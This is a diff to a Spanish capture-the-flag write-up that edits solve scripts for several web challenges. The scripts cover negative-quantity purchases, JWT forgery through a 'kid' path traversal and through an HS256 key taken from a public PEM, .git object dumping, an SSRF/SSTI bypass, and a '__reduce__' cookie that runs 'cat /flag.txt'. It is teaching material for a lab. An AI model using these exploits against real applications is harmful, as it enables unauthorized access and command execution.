@@ -311,12 +311,12 @@ la flag.
 
 ```bash
 # 1) "Comprar" -100 tazas: el total negativo infla el saldo.
-curl -s "$URL/" -c cookies.txt \
+curl -s -L "$URL/" -c cookies.txt \
   --data-urlencode "producto=taza" \
   --data-urlencode "cantidad=-100"
 
 # 2) Ahora sí, comprar la flag.
-curl -s "$URL/" -b cookies.txt \
+curl -s -L "$URL/" -b cookies.txt -c cookies.txt \
   --data-urlencode "producto=flag" \
   --data-urlencode "cantidad=1" | grep -i bitbastion
 ```
@@ -608,6 +608,7 @@ cuerpo = b64url({"usuario": "yo", "rango": "capitan"})
 firma = b64url(hmac.new(estandarte, f"{cabecera}.{cuerpo}".encode(), hashlib.sha256).digest())
 
 # 3) Instalar el pase forjado en la cookie 'fortaleza'.
+s.cookies.clear()   # descartar la cookie del login: si no, el servidor leería esa y no la nuestra
 s.cookies.set("fortaleza", f"{cabecera}.{cuerpo}.{firma}")
 ```
 
@@ -723,6 +724,7 @@ estandarte = s.get(BASE + "publico/estandarte.txt").content
 cabecera = b64url({"alg": "HS256", "kid": "../publico/estandarte.txt"})
 cuerpo = b64url({"usuario": "yo", "rango": "capitan"})
 firma = b64url(hmac.new(estandarte, f"{cabecera}.{cuerpo}".encode(), hashlib.sha256).digest())
+s.cookies.clear()   # descartar la cookie del login: si no, el servidor leería esa y no la nuestra
 s.cookies.set("fortaleza", f"{cabecera}.{cuerpo}.{firma}")
 
 # --- Murallas 5 y 6: SSRF (127.1 esquiva el filtro) + SSTI (palabras partidas) ---
@@ -904,7 +906,8 @@ pública como secreto**… y la clave pública la tenemos. Forjamos un pase `rol
 import os, base64, hashlib, hmac, json, urllib.request
 
 BASE = os.environ["URL"]
-b64u = lambda b: base64.urlsafe_b64encode(b).rstrip(b"=").decode()
+def b64u(datos):
+    return base64.urlsafe_b64encode(datos).rstrip(b"=").decode()
 
 pem = urllib.request.urlopen(BASE + "/clave.pem").read()           # el "secreto" HMAC
 hdr = b64u(json.dumps({"alg": "HS256", "typ": "JWT"}, separators=(",", ":")).encode())
@@ -943,7 +946,8 @@ objetos `HEAD → rama → commit → árbol → blobs`:
 import os, re, urllib.request, zlib
 
 BASE = os.environ["URL"] + "/.git/"
-leer = lambda p: urllib.request.urlopen(BASE + p).read()
+def leer(ruta):
+    return urllib.request.urlopen(BASE + ruta).read()
 
 def objeto(sha):
     crudo = zlib.decompress(leer(f"objects/{sha[:2]}/{sha[2:]}"))
@@ -955,7 +959,9 @@ commit = objeto(leer(ref).decode().strip())
 tree = objeto(re.search(rb"tree ([0-9a-f]{40})", commit).group(1).decode())
 i = 0
 while i < len(tree):                              # "<modo> <nombre>\x00<20 bytes sha>"
-    j = tree.index(b"\x00", i); sha = tree[j+1:j+21].hex(); i = j + 21
+    j = tree.index(b"\x00", i)
+    sha = tree[j + 1:j + 21].hex()
+    i = j + 21
     m = re.search(rb"BitBastion\{[^}]+\}", objeto(sha))
     if m:
         print(m.group().decode())
@@ -1132,9 +1138,20 @@ servidor respeta una directiva `__reduce__`: si el objeto la trae, «reconstruye
 función indicada con sus argumentos — el mismo mecanismo que hace peligroso a `pickle`.
 Forjamos una cookie que ejecute un comando:
 
-```bash
-PREFS=$(python -c "import base64,json;print(base64.urlsafe_b64encode(json.dumps({'__reduce__':['os.system','cat /flag.txt']}).encode()).decode().rstrip('='))")
-curl -s "$URL/" -H "Cookie: prefs=$PREFS"
+```python
+import base64
+import json
+import os
+import urllib.request
+
+URL = os.environ["URL"]
+
+# La directiva __reduce__ pide llamar a os.system con el comando como argumento.
+prefs = {"__reduce__": ["os.system", "cat /flag.txt"]}
+cookie = base64.urlsafe_b64encode(json.dumps(prefs).encode()).decode().rstrip("=")
+
+peticion = urllib.request.Request(URL + "/", headers={"Cookie": "prefs=" + cookie})
+print(urllib.request.urlopen(peticion).read().decode())
 ```
 
 ### Flag
